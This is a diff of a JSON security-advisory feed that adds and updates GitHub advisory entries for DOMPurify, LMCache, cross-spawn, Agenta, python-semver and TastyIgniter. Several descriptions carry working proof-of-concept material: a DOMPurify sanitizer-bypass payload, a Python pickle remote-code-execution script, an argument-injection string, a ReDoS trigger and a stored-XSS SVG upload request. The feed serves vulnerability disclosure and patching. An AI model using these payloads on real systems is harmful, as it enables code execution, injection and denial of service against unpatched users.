@@ -1,6 +1,6 @@
 {
-  "generatedAt": "2026-12-04T07:30:06.428Z",
-  "count": 846,
+  "generatedAt": "2026-12-04T20:16:39.730Z",
+  "count": 851,
   "advisories": [
     {
       "id": "CVE-2025-3248",
@@ -6098,7 +6098,7 @@
         }
       ],
       "kev": false,
-      "epss": 0.0328
+      "epss": 0.033
     },
     {
       "id": "CVE-2026-126187",
@@ -7643,6 +7643,45 @@
       "epss": 0.0118
     },
     {
+      "id": "CVE-2026-144292",
+      "ghsaId": "GHSA-hrxw-jjj6-2g2j",
+      "cve": "CVE-2026-144292",
+      "cwe": "CWE-79",
+      "sev": "high",
+      "summary": "DOMPurify SAFE_FOR_TEMPLATES bypass: nested <form> makes a template expression reassemble when sanitized output is reparsed",
+      "description": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.18 returns a string that contains no `{{` or `}}`, yet becomes a live `{{…}}` expression as soon as it is assigned to `innerHTML`. A template engine that compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option used for its documented purpose.\n\nReproduced on DOMPurify 3.4.18 (npm `latest`) in Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case is still scrubbed correctly, so this is a gap in the existing protection.\n\n### Details\n\nSAFE_FOR_TEMPLATES is enforced in two places in `src/purify.ts`, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (around line 2122):\n\n   ```ts\n   /* Sanitize element content to be template-safe */\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. After serialization, a tree scrub that only runs when the serialized output contains a marker (around line 2872):\n\n   ```ts\n   if (\n     SAFE_FOR_TEMPLATES &&\n     regExpTest(EXPRESSIONS.TMPL_MARKER_SERIALIZED, serializedHTML)\n   ) {\n     _scrubOwnCharacterData(body);\n     serializedHTML = WHOLE_DOCUMENT ? body.outerHTML : body.innerHTML;\n   }\n   ```\n\n   with `TMPL_MARKER_SERIALIZED = /{{|}}|\\${|<%|%>|&lt;%|%&gt;/` in `src/regexp.ts`.\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nStep 1, first parse (inside DOMPurify). `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The tree has three separate text nodes, `{`, `{…}` and `}`, with an element between them. No single text node contains `{{` or `}}`, so the per-node scrub does nothing.\n\nStep 2, serialization:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string contains no `{{` or `}}` (a `<form>` tag sits between the braces), so `TMPL_MARKER_SERIALIZED` does not match and the post-serialization scrub is skipped. Even if it ran, it works on the same tree, where the fragments are separate text nodes.\n\nStep 3, second parse (in the consumer). W",
+      "publishedAt": "2026-12-03T23:56:52Z",
+      "updatedAt": "2026-12-03T23:56:53Z",
+      "url": "https://github.com/advisories/GHSA-hrxw-jjj6-2g2j",
+      "references": [
+        "https://github.com/cure53/DOMPurify/security/advisories/GHSA-hrxw-jjj6-2g2j",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-144292",
+        "https://github.com/cure53/DOMPurify/pull/1744",
+        "https://github.com/cure53/DOMPurify/commit/d05b24333a25f6f2e949493749523563f15230e2",
+        "https://github.com/cure53/DOMPurify/releases/tag/3.5.0",
+        "https://github.com/advisories/GHSA-hrxw-jjj6-2g2j"
+      ],
+      "patchUrls": [
+        "https://github.com/cure53/DOMPurify/pull/1744",
+        "https://github.com/cure53/DOMPurify/commit/d05b24333a25f6f2e949493749523563f15230e2"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "dompurify",
+          "lt": "3.5.0",
+          "id": "CVE-2026-144292",
+          "ghsaId": "GHSA-hrxw-jjj6-2g2j",
+          "cve": "CVE-2026-144292",
+          "cwe": "CWE-79",
+          "sev": "high",
+          "note": "DOMPurify SAFE_FOR_TEMPLATES bypass: nested <form> makes a template expression reassemble when sanitized output is reparsed"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0117
+    },
+    {
       "id": "CVE-2026-140238",
       "ghsaId": "GHSA-mpg7-vg3p-wc3m",
       "cve": "CVE-2026-140238",
@@ -8483,6 +8522,56 @@
       "epss": 0.0103
     },
     {
+      "id": "CVE-2026-105192",
+      "ghsaId": "GHSA-w5f2-9q9c-ff4h",
+      "cve": "CVE-2026-105192",
+      "cwe": "CWE-306",
+      "sev": "critical",
+      "summary": "LMCache: Remote code execution via unsafe deserialization in multiprocess mode transport",
+      "description": "### Summary\n\nLMCache is vulnerable to Unauthenticated Remote Code Execution via Pickle Deserialization on the Multiprocess ZMQ Transport\n\n\n\n### Details\n\nLMCache multiprocess mode, also called distributed mode, opens an unauthenticated ZeroMQ ROUTER so worker processes can register and share KV cache blocks. The intended clients are sibling LMCache processes. There is no CURVE, ZAP, password, or message authentication on that socket. LMCache used only inside a vLLM process does not open this port. The transport binds to localhost unless the operator sets a routable address with --host, which is how multi-node deployments let peers connect. The 9.8 score is for that routable configuration. A stock single-host install that leaves the default bind is not reachable from other machines.\n\nMessages on the socket are msgpack. Extension code 1 is registered for DeviceIPCWrapper and is passed to DeviceIPCWrapper.Deserialize in lmcache/v1/platform/base/ipc_wrapper.py, which calls pickle.loads. That hook runs from ext_hook in lmcache/v1/multiprocess/custom_types.py while the server is still decoding REGISTER_KV_CACHE arguments, before the handler runs. A single unauthenticated ZMQ DEALER message to the transport port (default 5555) therefore executes code as the user the LMCache process runs as. Official container images run that process as root.\n\nThe decode path shipped in v0.3.9. It has been fixed in 0.5.6.\n\n\n\n### Proof of concept\n\nStep 1 - Start multiprocess mode bound to a routable address\n\n\nThis is the documented multi-node setting. The ZMQ transport listens on port 5555.\n\n```\n   python -m lmcache.v1.multiprocess.http_server \\\n    --http-host 127.0.0.1 --http-port 8080 \\\n    --host 0.0.0.0 --port 5555 \\\n    --l1-size-gb 0.25 --eviction-policy LRU \\\n    --hash-algorithm blake3 --instance-id mp-node-01\n```\nStep 2 - Build a REGISTER_KV_CACHE frame whose cache slot is a pickle\n\n\nPayload slot 1 is a msgpack extension with code 1. The server unpickles that body while it is still decoding arguments. The command writes id to /tmp/zmq_pwn.\n\n```\nimport os\nimport pickle\nimport msgspec\nimport zmq\n\nclass EvilPayload:\n    def __init__(self, cmd):\n        self.cmd = cmd\n    def __reduce__(self):\n        return (os.system, (self.cmd,))\n\nevil_pickle = pickle.dumps(EvilPayload(\"id > /tmp/zmq_pwn 2>&1\"))\n\nREGISTER_KV_CACHE = 1\nEXT_CODE = 1\nNUM_PAYLOADS = 7\nKVCACHE_INDEX = 1\n\nb_uid = msgspec.msgpack.encode(0)\nb_type = msgspec.msgpack.encode(REGISTER_KV_CACHE)\npayloads = [msgspec.msgp",
+      "publishedAt": "2026-10-16T20:08:44Z",
+      "updatedAt": "2026-12-04T17:14:16Z",
+      "url": "https://github.com/advisories/GHSA-w5f2-9q9c-ff4h",
+      "references": [
+        "https://github.com/LMCache/LMCache/security/advisories/GHSA-w5f2-9q9c-ff4h",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-105192",
+        "https://github.com/LMCache/LMCache/pull/5644",
+        "https://github.com/LMCache/LMCache/pull/5684",
+        "https://github.com/LMCache/LMCache/pull/5685",
+        "https://github.com/LMCache/LMCache/commit/160b6dec469edb765efd1fad42aca5a438b08bb5",
+        "https://github.com/LMCache/LMCache/commit/62f74c417dfe1ba56761733fd25dc8209a192f20",
+        "https://github.com/LMCache/LMCache/commit/767c7e367bbdc357c445cf7bd2ed259cff8d5865",
+        "https://blog.lmcache.ai/en/2026/10/13/an-update-on-cve-2026-105192",
+        "https://github.com/LMCache/LMCache/blob/v0.3.9/lmcache/v1/multiprocess/custom_types.py",
+        "https://github.com/LMCache/LMCache/blob/v0.5.5/lmcache/v1/platform/base/ipc_wrapper.py",
+        "https://research.jfrog.com/vulnerabilities/lmcache-is-vulnerable-to-unauthenticated-remote-code-execution-via-pickle-deserialization-on-the-multiprocess-zmq-transport-cve-2026-105192-jfsa-2026-001694382"
+      ],
+      "patchUrls": [
+        "https://github.com/LMCache/LMCache/pull/5644",
+        "https://github.com/LMCache/LMCache/pull/5684",
+        "https://github.com/LMCache/LMCache/pull/5685",
+        "https://github.com/LMCache/LMCache/commit/160b6dec469edb765efd1fad42aca5a438b08bb5",
+        "https://github.com/LMCache/LMCache/commit/62f74c417dfe1ba56761733fd25dc8209a192f20",
+        "https://github.com/LMCache/LMCache/commit/767c7e367bbdc357c445cf7bd2ed259cff8d5865"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "lmcache",
+          "ge": "0.3.9",
+          "lt": "0.5.6",
+          "id": "CVE-2026-105192",
+          "ghsaId": "GHSA-w5f2-9q9c-ff4h",
+          "cve": "CVE-2026-105192",
+          "cwe": "CWE-306",
+          "sev": "critical",
+          "note": "LMCache: Remote code execution via unsafe deserialization in multiprocess mode transport"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0102
+    },
+    {
       "id": "CVE-2026-140102",
       "ghsaId": "GHSA-hvp5-3mrg-q5hg",
       "cve": "CVE-2026-140102",
@@ -8551,56 +8640,6 @@
           "cwe": "CWE-248",
           "sev": "high",
           "note": "http-proxy-middleware: Unauthenticated remote gateway crash via an `Upgrade` request to a path outside `pathFilter` followed by a TCP RST (ws: true)"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0102
-    },
-    {
-      "id": "CVE-2026-105192",
-      "ghsaId": "GHSA-w5f2-9q9c-ff4h",
-      "cve": "CVE-2026-105192",
-      "cwe": "CWE-306",
-      "sev": "critical",
-      "summary": "LMCache: Remote code execution via unsafe deserialization in multiprocess mode transport",
-      "description": "### Summary\n\nLMCache is vulnerable to Unauthenticated Remote Code Execution via Pickle Deserialization on the Multiprocess ZMQ Transport\n\n\n\n### Details\n\nLMCache multiprocess mode, also called distributed mode, opens an unauthenticated ZeroMQ ROUTER so worker processes can register and share KV cache blocks. The intended clients are sibling LMCache processes. There is no CURVE, ZAP, password, or message authentication on that socket. LMCache used only inside a vLLM process does not open this port. The transport binds to localhost unless the operator sets a routable address with --host, which is how multi-node deployments let peers connect. The 9.8 score is for that routable configuration. A stock single-host install that leaves the default bind is not reachable from other machines.\n\nMessages on the socket are msgpack. Extension code 1 is registered for DeviceIPCWrapper and is passed to DeviceIPCWrapper.Deserialize in lmcache/v1/platform/base/ipc_wrapper.py, which calls pickle.loads. That hook runs from ext_hook in lmcache/v1/multiprocess/custom_types.py while the server is still decoding REGISTER_KV_CACHE arguments, before the handler runs. A single unauthenticated ZMQ DEALER message to the transport port (default 5555) therefore executes code as the user the LMCache process runs as. Official container images run that process as root.\n\nThe decode path shipped in v0.3.9. It is still present in the latest PyPI release, v0.5.5, in the v0.5.6 release candidates through v0.5.6rc3, and on the dev branch as of 2026-10-07. No fixed version has been published.\n\n\n\n### Proof of concept\n\nStep 1 - Start multiprocess mode bound to a routable address\n\n\nThis is the documented multi-node setting. The ZMQ transport listens on port 5555.\n\n```\n   python -m lmcache.v1.multiprocess.http_server \\\n    --http-host 127.0.0.1 --http-port 8080 \\\n    --host 0.0.0.0 --port 5555 \\\n    --l1-size-gb 0.25 --eviction-policy LRU \\\n    --hash-algorithm blake3 --instance-id mp-node-01\n```\nStep 2 - Build a REGISTER_KV_CACHE frame whose cache slot is a pickle\n\n\nPayload slot 1 is a msgpack extension with code 1. The server unpickles that body while it is still decoding arguments. The command writes id to /tmp/zmq_pwn.\n\n```\nimport os\nimport pickle\nimport msgspec\nimport zmq\n\nclass EvilPayload:\n    def __init__(self, cmd):\n        self.cmd = cmd\n    def __reduce__(self):\n        return (os.system, (self.cmd,))\n\nevil_pickle = pickle.dumps(EvilPayload(\"id > /tmp/zmq_pwn 2>&1\"))\n\nREGISTER_KV_CACHE = 1\nE",
-      "publishedAt": "2026-10-16T20:08:44Z",
-      "updatedAt": "2026-11-24T09:58:59Z",
-      "url": "https://github.com/advisories/GHSA-w5f2-9q9c-ff4h",
-      "references": [
-        "https://github.com/LMCache/LMCache/security/advisories/GHSA-w5f2-9q9c-ff4h",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-105192",
-        "https://github.com/LMCache/LMCache/pull/5644",
-        "https://github.com/LMCache/LMCache/pull/5684",
-        "https://github.com/LMCache/LMCache/pull/5685",
-        "https://github.com/LMCache/LMCache/commit/160b6dec469edb765efd1fad42aca5a438b08bb5",
-        "https://github.com/LMCache/LMCache/commit/62f74c417dfe1ba56761733fd25dc8209a192f20",
-        "https://github.com/LMCache/LMCache/commit/767c7e367bbdc357c445cf7bd2ed259cff8d5865",
-        "https://blog.lmcache.ai/en/2026/10/13/an-update-on-cve-2026-105192",
-        "https://github.com/LMCache/LMCache/blob/v0.3.9/lmcache/v1/multiprocess/custom_types.py",
-        "https://github.com/LMCache/LMCache/blob/v0.5.5/lmcache/v1/platform/base/ipc_wrapper.py",
-        "https://research.jfrog.com/vulnerabilities/lmcache-is-vulnerable-to-unauthenticated-remote-code-execution-via-pickle-deserialization-on-the-multiprocess-zmq-transport-cve-2026-105192-jfsa-2026-001694382"
-      ],
-      "patchUrls": [
-        "https://github.com/LMCache/LMCache/pull/5644",
-        "https://github.com/LMCache/LMCache/pull/5684",
-        "https://github.com/LMCache/LMCache/pull/5685",
-        "https://github.com/LMCache/LMCache/commit/160b6dec469edb765efd1fad42aca5a438b08bb5",
-        "https://github.com/LMCache/LMCache/commit/62f74c417dfe1ba56761733fd25dc8209a192f20",
-        "https://github.com/LMCache/LMCache/commit/767c7e367bbdc357c445cf7bd2ed259cff8d5865"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "lmcache",
-          "ge": "0.3.9",
-          "lt": "0.5.6",
-          "id": "CVE-2026-105192",
-          "ghsaId": "GHSA-w5f2-9q9c-ff4h",
-          "cve": "CVE-2026-105192",
-          "cwe": "CWE-306",
-          "sev": "critical",
-          "note": "LMCache: Remote code execution via unsafe deserialization in multiprocess mode transport"
         }
       ],
       "kev": false,
@@ -9594,6 +9633,68 @@
       "epss": 0.0091
     },
     {
+      "id": "CVE-2026-137198",
+      "ghsaId": "GHSA-m6qr-m48x-3xhh",
+      "cve": "CVE-2026-137198",
+      "cwe": "CWE-88",
+      "sev": "high",
+      "summary": "cross-spawn: Argument injection on Windows via backslashes before a double quote",
+      "description": "### Impact\n\nOn Windows, when `cross-spawn` runs a command through `cmd.exe`, it quotes each argument and doubles the backslashes that precede a double quote or the end of the argument, so that they aren't taken as escaping the quote.\n\nSince `7.0.4`, `7.0.5` and `6.0.6`, which changed the regular expressions to fix a ReDoS vulnerability (GHSA-3xgq-45jj-v275), backslash runs weren't doubled correctly: `7.0.4` didn't double them at all, and `7.0.5`, `7.0.6` and `6.0.6` added only one backslash to each run. An argument with two or more backslashes before a double quote, or at its end, had its closing quote escaped, which let it split into extra arguments or swallow the next ones:\n\n```js\nconst spawn = require('cross-spawn');\n\n// On Windows, the program received two arguments: `x\\\\` and `--evil`\nspawn.sync('foo.cmd', ['x\\\\\\\\\" --evil']);\n```\n\nThe caller can't tell: the command still exits successfully and nothing is written to stderr. Even an ordinary directory path such as `C:\\some\\dir\\\\` makes the caller's following arguments disappear.\n\nApplications are affected if they pass untrusted input as arguments to a command that runs through `cmd.exe` on Windows, which includes every npm cmd-shim in `node_modules/.bin`. The impact depends on the program: one that accepts extra arguments may act on the injected ones, e.g. a tool called with `--check` receiving an injected `--write`, while one that rejects an unexpected argument fails instead. This doesn't allow running other commands. Other platforms aren't affected.\n\n### Patches\n\nThis is fixed in `7.1.0` and `6.0.7`, which escape backslashes with a loop that handles any number of them in linear time.\n\n### Workarounds\n\nValidate untrusted input so that only a safe subset is allowed.\n\n### Credits\n\nMOXY Studio thanks Duong Bui Thai ([LinkedIn](https://www.linkedin.com/in/thaiducng/)) for privately reporting this vulnerability, and both @trackoor and @ogffx for independently reporting and fixing it in #188 and #190.",
+      "publishedAt": "2026-12-04T00:14:09Z",
+      "updatedAt": "2026-12-04T00:14:11Z",
+      "url": "https://github.com/advisories/GHSA-m6qr-m48x-3xhh",
+      "references": [
+        "https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-m6qr-m48x-3xhh",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-137198",
+        "https://github.com/moxystudio/node-cross-spawn/issues/188",
+        "https://github.com/moxystudio/node-cross-spawn/pull/160",
+        "https://github.com/moxystudio/node-cross-spawn/pull/162",
+        "https://github.com/moxystudio/node-cross-spawn/pull/191",
+        "https://github.com/moxystudio/node-cross-spawn/pull/192",
+        "https://github.com/moxystudio/node-cross-spawn/commit/1b71aa519a2e4f97d1f3ee27f0e2fc24ba17cf1a",
+        "https://github.com/moxystudio/node-cross-spawn/commit/244ffeaa8473de0080c93ebbf779bb953b94114b",
+        "https://github.com/moxystudio/node-cross-spawn/releases/tag/v6.0.7",
+        "https://github.com/moxystudio/node-cross-spawn/releases/tag/v7.1.0",
+        "https://github.com/advisories/GHSA-m6qr-m48x-3xhh"
+      ],
+      "patchUrls": [
+        "https://github.com/moxystudio/node-cross-spawn/pull/160",
+        "https://github.com/moxystudio/node-cross-spawn/pull/162",
+        "https://github.com/moxystudio/node-cross-spawn/pull/191",
+        "https://github.com/moxystudio/node-cross-spawn/pull/192",
+        "https://github.com/moxystudio/node-cross-spawn/commit/1b71aa519a2e4f97d1f3ee27f0e2fc24ba17cf1a",
+        "https://github.com/moxystudio/node-cross-spawn/commit/244ffeaa8473de0080c93ebbf779bb953b94114b"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "cross-spawn",
+          "ge": "7.0.4",
+          "lt": "7.1.0",
+          "id": "CVE-2026-137198",
+          "ghsaId": "GHSA-m6qr-m48x-3xhh",
+          "cve": "CVE-2026-137198",
+          "cwe": "CWE-88",
+          "sev": "high",
+          "note": "cross-spawn: Argument injection on Windows via backslashes before a double quote"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "cross-spawn",
+          "ge": "6.0.6",
+          "lt": "6.0.7",
+          "id": "CVE-2026-137198",
+          "ghsaId": "GHSA-m6qr-m48x-3xhh",
+          "cve": "CVE-2026-137198",
+          "cwe": "CWE-88",
+          "sev": "high",
+          "note": "cross-spawn: Argument injection on Windows via backslashes before a double quote"
+        }
+      ],
+      "kev": false,
+      "epss": 0.009
+    },
+    {
       "id": "CVE-2026-122247",
       "ghsaId": "GHSA-25qc-m4pw-2w8r",
       "cve": "CVE-2026-122247",
@@ -9755,6 +9856,44 @@
       ],
       "kev": false,
       "epss": 0.0089
+    },
+    {
+      "id": "CVE-2026-142652",
+      "ghsaId": "GHSA-96p7-33vc-xgf2",
+      "cve": "CVE-2026-142652",
+      "cwe": "CWE-89",
+      "sev": "high",
+      "summary": "Agenta: SQL injection in tracing full-text content filter",
+      "description": "### Impact\n\nThe full-text `content` filter used by the span query endpoint (`POST /api/spans/query`) inserted the user-supplied search term into the SQL query without parameter binding or escaping. A single quote in the search term ends the SQL string literal, and the rest of the term runs as SQL.\n\nAny authenticated user who can view spans in their own project can send this filter. The query runs against the tracing database, so an attacker can read tracing data from every project and every tenant, including other tenants' traces and spans. The attacker reads the data blind, for example through boolean or timing conditions.\n\nThe tracing data is stored in a separate Postgres database. Users, API keys and secrets are stored in a different database, and this query cannot reach them.\n\n### Affected code\n\n`api/oss/src/dbs/postgres/tracing/utils.py`, function `_handle_fts_field`.\n\n### Patches\n\nThe issue is fixed in version 0.122.5. The search term is now passed to `websearch_to_tsquery` as a bound query parameter. A regression test covers quoted and SQL-like search terms.\n\n### Workarounds\n\nThere is no workaround. Upgrade to 0.122.5 or later. Self-hosted operators can reduce the impact by running the API with a database role that is not a superuser and that has access only to the Agenta databases.\n\n### Credits\n\nReported by Lee Zhi Yang ([@Xeraaaaaaa](https://github.com/Xeraaaaaaa)).",
+      "publishedAt": "2026-12-03T17:59:37Z",
+      "updatedAt": "2026-12-03T17:59:38Z",
+      "url": "https://github.com/advisories/GHSA-96p7-33vc-xgf2",
+      "references": [
+        "https://github.com/Agenta-AI/agenta/security/advisories/GHSA-96p7-33vc-xgf2",
+        "https://github.com/Agenta-AI/agenta/pull/7529",
+        "https://github.com/Agenta-AI/agenta/commit/345d6d3e22bc0ece92ebefdf11d8e453c658e51c",
+        "https://github.com/Agenta-AI/agenta/releases/tag/v0.122.5",
+        "https://github.com/advisories/GHSA-96p7-33vc-xgf2"
+      ],
+      "patchUrls": [
+        "https://github.com/Agenta-AI/agenta/pull/7529",
+        "https://github.com/Agenta-AI/agenta/commit/345d6d3e22bc0ece92ebefdf11d8e453c658e51c"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "agenta",
+          "lt": "0.122.5",
+          "id": "CVE-2026-142652",
+          "ghsaId": "GHSA-96p7-33vc-xgf2",
+          "cve": "CVE-2026-142652",
+          "cwe": "CWE-89",
+          "sev": "high",
+          "note": "Agenta: SQL injection in tracing full-text content filter"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0088
     },
     {
       "id": "CVE-2026-135389",
@@ -10077,9 +10216,9 @@
       "cwe": "CWE-1333",
       "sev": "high",
       "summary": "python-semver: Super-quadratic ReDoS in _LAST_NUMBER via attacker-controlled version strings",
-      "description": "## Summary\n`python-semver/python-semver` is the Python Semantic Versioning library published on PyPI as `semver`. At `src/semver/version.py:95` it defines:\n\n```python\n_LAST_NUMBER = re.compile(r\"(?:[^\\d]*(\\d+)[^\\d]*)+\")\n```\n\nThe pattern is used by `bump_build()` to find and increment the last numeric component of a version string's build metadata. Its outer repeated group `(?:[^\\d]*(\\d+)[^\\d]*)+` contains two unbounded `[^\\d]*` quantifiers plus `\\d+`, and adjacent repetitions can consume the same run of non-digit characters. When the build metadata is a long alphabetic string with no digits, the engine must try an enormous number of ways to divide that run among the quantifiers before the overall match fails, producing super-quadratic catastrophic backtracking, a CWE-1333 (Inefficient Regular Expression Complexity / ReDoS) condition.\n\nThe vulnerability is reachable end to end through the public API `semver.Version.parse(\"1.0.0+\" + \"a\" * N).bump_build()`: the library's `BUILD_IDENTIFIER` rule is `[0-9a-zA-Z-]+`, so an arbitrarily long all-letter build identifier parses successfully and is then passed to the vulnerable search. The untrusted input surface is any version string supplied by an external party: package manifests and dependency constraints, version validation in CI and release pipelines, registry metadata, SBOM imports, update-check services, and multi-tenant version-policy validation. A roughly 32 KB build identifier blocks the parsing process for about 15 seconds, and longer values reach minute scale. Python's regular-expression engine cannot be interrupted by a timeout during that work.\n\nThe ambiguity inside `_LAST_NUMBER` is structural: the trailing `[^\\d]*` of one iteration and the leading `[^\\d]*` of the next iteration can consume the same characters, and there is no separator that forces a unique division. With no digit anywhere in the input, the engine keeps generating new candidate partitions for the outer `+`, each of which must then fail at the mandatory digits, until the search has explored a combinatorial number of possibilities. The control run with interleaved digits confirms that the presence of a matchable `\\d` collapses the search to linear time.\n\n## Affected version\n- Repository: `python-semver/python-semver`; package: `semver`.\n- Affected release: latest release tag `3.1.0`, with master HEAD `f3c7138120d7f49e190bd7c555c6e7eb155b482d`; the pattern is present in both and unfixed.\n- Regex definition: `src/semver/version.py:95`.\n- ",
+      "description": "## Summary\n`python-semver/python-semver` is the Python Semantic Versioning library published on PyPI as `semver`. At `src/semver/version.py:95` it defines:\n\n```python\n_LAST_NUMBER = re.compile(r\"(?:[^\\d]*(\\d+)[^\\d]*)+\")\n```\n\nThe pattern is used by `bump_build()` to find and increment the last numeric component of a version string's build metadata. Its outer repeated group `(?:[^\\d]*(\\d+)[^\\d]*)+` contains two unbounded `[^\\d]*` quantifiers plus `\\d+`, and adjacent repetitions can consume the same run of non-digit characters. When the build metadata is a long alphabetic string with no digits, the engine must try an enormous number of ways to divide that run among the quantifiers before the overall match fails, producing super-quadratic catastrophic backtracking, a CWE-1333 (Inefficient Regular Expression Complexity / ReDoS) condition.\n\nThe vulnerability is reachable end to end through the public API `semver.Version.parse(\"1.0.0+\" + \"a\" * N).bump_build()`: the library's `BUILD_IDENTIFIER` rule is `[0-9a-zA-Z-]+`, so an arbitrarily long all-letter build identifier parses successfully and is then passed to the vulnerable search. The untrusted input surface is any version string supplied by an external party: package manifests and dependency constraints, version validation in CI and release pipelines, registry metadata, SBOM imports, update-check services, and multi-tenant version-policy validation. A roughly 32 KB build identifier blocks the parsing process for about 15 seconds, and longer values reach minute scale. Python's regular-expression engine cannot be interrupted by a timeout during that work.\n\nThe ambiguity inside `_LAST_NUMBER` is structural: the trailing `[^\\d]*` of one iteration and the leading `[^\\d]*` of the next iteration can consume the same characters, and there is no separator that forces a unique division. With no digit anywhere in the input, the engine keeps generating new candidate partitions for the outer `+`, each of which must then fail at the mandatory digits, until the search has explored a combinatorial number of possibilities. The control run with interleaved digits confirms that the presence of a matchable `\\d` collapses the search to linear time.\n\n## Affected version\n- Repository: `python-semver/python-semver`; package: `semver`.\n- Affected release: latest release tag `3.1.0`, with master HEAD `f3c7138120d7f49e190bd7c555c6e7eb155b482d`\n- Regex definition: `src/semver/version.py:95`.\n- Trigger chain: `src/semver/version.py:424` (`",
       "publishedAt": "2026-12-01T19:08:01Z",
-      "updatedAt": "2026-12-01T19:08:02Z",
+      "updatedAt": "2026-12-04T17:16:12Z",
       "url": "https://github.com/advisories/GHSA-3qgw-g8j9-rcg4",
       "references": [
         "https://github.com/python-semver/python-semver/security/advisories/GHSA-3qgw-g8j9-rcg4",
@@ -10106,6 +10245,44 @@
       ],
       "kev": false,
       "epss": 0.0086
+    },
+    {
+      "id": "CVE-2026-69177",
+      "ghsaId": "GHSA-mqg7-fw3f-mhp7",
+      "cve": "CVE-2026-69177",
+      "cwe": "CWE-79",
+      "sev": "medium",
+      "summary": "TastyIgniter allows stored XSS via file upload",
+      "description": "### Summary\nStored XSS via uploading SVG files \n\n### Details\nIt is possible to upload SVG files that contains XSS.\n\n### PoC\n\n- login as admin\n- create the following SVG file\n\n```\n<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"400\" height=\"400\" viewBox=\"0 0 124 124\" fill=\"none\">\n<rect width=\"124\" height=\"124\" rx=\"24\" fill=\"#000000\"/>\n   <script type=\"text/javascript\">  \n      alert(1);\n   </script>\n</svg>\n```  \n\n- upload the SVG file in media manager\n\n```\nPOST /admin/media_manager HTTP/1.1\nHost: localhost:8888\nContent-Length: 514\nsec-ch-ua-platform: \"Linux\"\nX-CSRF-TOKEN: #####\nCache-Control: no-cache\nAccept-Language: en-US,en;q=0.9\nsec-ch-ua: \"Not-A.Brand\";v=\"24\", \"Chromium\";v=\"146\"\nsec-ch-ua-mobile: ?0\nX-IGNITER-FILEUPLOAD: mediamanager\nX-Requested-With: XMLHttpRequest\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36\nAccept: application/json\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundaryc7RU1N0XsTAvSLFw\nOrigin: http://localhost:8888\nSec-Fetch-Site: same-origin\nSec-Fetch-Mode: cors\nSec-Fetch-Dest: empty\nReferer: http://localhost:8888/admin/media_manager\nAccept-Encoding: gzip, deflate, br\nCookie: laravel_session=eyJpdiI6IkxRY3hrdXkyY01mN3RONXZwNjlDRnc9PSIsInZhbHVlIjoibkZSNHNWWW5hTDZtWXpIbmdnUkM0aFJZZFJRM2V5czVXWUd6TkxwUVFhUUplVGNuY3B5Z1NKZk9TMlc1R1c3akhoakpaUE9MM0ZUcW5tclBtZi80ZXExR3hpUm5hOU40UDl0NWNSWUpNUmNmU043Qmx4aEk4ZWxQQnZUanBPUHoiLCJtYWMiOiI5YmRkMGQ0M2I5M2EzYzRmNGJjOGU5ODhkY2M2MmU1MmI0ODYzYjc5YjQ2OTIzY2Y2NDJiZTRhZDBmOTQyNDUwIiwidGFnIjoiIn0%3D; remember_igniter-admin_d89cc32487145546aea44c0efb53f29c32adfc35=eyJpdiI6InF4RFZUdStuQkY0cGRLU2s4NUFiQ1E9PSIsInZhbHVlIjoiUjMyRUp6UGI3ZFRsL0dhY3pDSUhtMDJaY3Y5bXZ6SFlkQVR5MzZzdGZOT2ZRdExFQ1FJRUh5NDVmQlV0d0tNUXRackcxbTh0YWcxbHphV3dmTVdrNjR5aExhdzZUUFdLQ1JsSEhiMUlZRE1IblBuTFhmdVJWZFc5bFpicU4vS1BUZDh5OGRUMERTU1dsOEdnZVp0bXNpUFI5ZWFPM29RaGl3czU0cnlKczFsN0U4OGFnRWNjREM3aWFSRUtaYTVVTkRmSkV4RXlzZGRiK3RRcGVmOVk2dG1ud0NBaXVFTDRHRVM0Nk9MWDNaUT0iLCJtYWMiOiJiZjA3OGVhMjZlZjQ5ZDczNDkxYmQ3NDBmYWFmNGI5NjNkZDFkMmI0ODAwMTU2MmE5MjMwNjJlMzU0OGM1ODg5IiwidGFnIjoiIn0%3D; 